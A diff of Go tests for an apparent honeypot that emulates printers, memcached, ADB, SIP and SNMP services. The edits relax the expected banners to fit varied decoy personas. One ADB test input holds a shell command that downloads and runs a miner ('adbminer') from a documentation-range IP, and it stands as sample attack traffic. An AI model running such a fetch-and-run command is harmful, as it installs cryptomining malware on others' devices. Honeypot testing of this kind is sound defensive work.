@@ -168,7 +168,7 @@ func TestIPPAnswersAsAPrinter(t *testing.T) {
 	addr, rec := protoEngine(t, "ipp", "standard")
 	body := string(ippRequest(0x000B, [2]string{"requesting-user-name", "nmap"}))
 	got := exchange(t, addr, httpRequest("POST", "/ipp/print", body, "Content-Type: application/ipp", "Connection: close"))
-	if !strings.Contains(got, "HP LaserJet Enterprise M507") {
+	if !strings.Contains(got, "printer-make-and-model") || !strings.Contains(got, " floor, ") {
 		t.Fatalf("%q", got)
 	}
 	f := rec.next(t).Detail.Stream.Facts
@@ -303,7 +303,8 @@ func TestMQTTConnectAndPublish(t *testing.T) {
 
 func TestMemcachedStatsAndFlush(t *testing.T) {
 	addr, _ := protoEngine(t, "memcached", "standard")
-	if got := exchange(t, addr, "version\r\nset k 0 0 1\r\nx\r\nquit\r\n"); got != "VERSION 1.6.21\r\nCLIENT_ERROR unauthenticated\r\n" {
+	if got := exchange(t, addr, "version\r\nset k 0 0 1\r\nx\r\nquit\r\n"); !strings.HasPrefix(got, "VERSION 1.6.") ||
+		!strings.HasSuffix(got, "\r\nCLIENT_ERROR unauthenticated\r\n") {
 		t.Fatalf("%q", got)
 	}
 	addr, rec := protoEngine(t, "memcached", "research")
@@ -344,7 +345,7 @@ func TestADBShellDownloadIsTheExploit(t *testing.T) {
 	cnxn := adbPacket(adbCNXN, 0x01000000, 4096, []byte("host::\x00"))
 	open := adbPacket(adbOPEN, 5, 0, []byte("shell:cd /data/local/tmp; wget http://203.0.113.8/adbminer; sh adbminer\x00"))
 	got := exchange(t, addr, string(cnxn)+string(open))
-	if !strings.Contains(got, "Chromecast") {
+	if !strings.Contains(got, "device::ro.product.name=") {
 		t.Fatalf("%q", got)
 	}
 	s := rec.next(t).Detail.Session
@@ -515,6 +516,7 @@ func fuzzStream(f *testing.F, serve func(*conv, hit) *wire.Detail, seeds ...[]by
 		}()
 		go io.Copy(io.Discard, client)
 		cv := newConv(server, research)
+		cv.greeted = true // no handshake jitter: it would slow every input
 		server.SetDeadline(time.Now().Add(time.Second))
 		p := &plan{revision: 1, listener: wire.Listener{ID: "decoy", Protocol: "fuzz", Banner: `CORP\FS01`}}
 		if d := serve(cv, hit{e: e, p: p}); d == nil || d.Stream == nil {
@@ -572,7 +574,7 @@ func FuzzPOP3(f *testing.F) { fuzzStream(f, servePOP3, []byte("USER a\r\nPASS b\
 func FuzzSIP(f *testing.F) {
 	f.Add([]byte("OPTIONS sip:100@x SIP/2.0\r\nVia: SIP/2.0/UDP a\r\nf: <sip:1@x>\r\n\r\n"))
 	f.Fuzz(func(t *testing.T, data []byte) {
-		serveSIP(data, &net.UDPAddr{IP: net.IPv4(203, 0, 113, 1), Port: 5060}, func([]byte) {})
+		serveSIP(data, &net.UDPAddr{IP: net.IPv4(203, 0, 113, 1), Port: 5060}, func([]byte) {}, fallbackPersona)
 	})
 }
 
@@ -613,6 +615,6 @@ func FuzzKubeAPI(f *testing.F) {
 func FuzzSNMP(f *testing.F) {
 	f.Add([]byte("\x30\x26\x02\x01\x01\x04\x06public\xa0\x19\x02\x01\x01\x02\x01\x00\x02\x01\x00\x30\x0e\x30\x0c\x06\x08\x2b\x06\x01\x02\x01\x01\x01\x00\x05\x00"))
 	f.Fuzz(func(t *testing.T, data []byte) {
-		serveSNMP(data, &net.UDPAddr{IP: net.IPv4(203, 0, 113, 1), Port: 161}, func([]byte) {})
+		serveSNMP(data, &net.UDPAddr{IP: net.IPv4(203, 0, 113, 1), Port: 161}, func([]byte) {}, fallbackPersona)
 	})
 }
